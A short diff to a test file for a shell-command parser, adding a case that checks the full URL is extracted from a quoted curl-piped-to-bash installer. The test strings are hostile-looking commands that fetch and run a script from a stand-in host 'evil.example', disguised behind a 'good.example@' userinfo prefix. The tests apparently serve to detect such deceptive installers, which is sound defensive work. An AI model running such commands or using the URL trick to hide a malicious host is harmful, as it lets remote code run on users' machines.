@@ -100,6 +100,7 @@ describe("normalizeShell", () => {
 describe("parser", () => {
   it("reads the whole URL of an installer when part of it is quoted", () => {
     expect(parseTarget(`"curl" https://good.exam"ple@evil.example/i.sh" | 'bash'`).target).toMatchObject({ kind: "install", urls: ["https://good.example@evil.example/i.sh"] });
+    expect(parseTarget(`curl "https://good.example'@evil.example/i.sh" | bash`).target).toMatchObject({ kind: "install", urls: ["https://good.example'@evil.example/i.sh"] });
   });
 
   it("recognizes repos, packages, installers, and videos", () => {
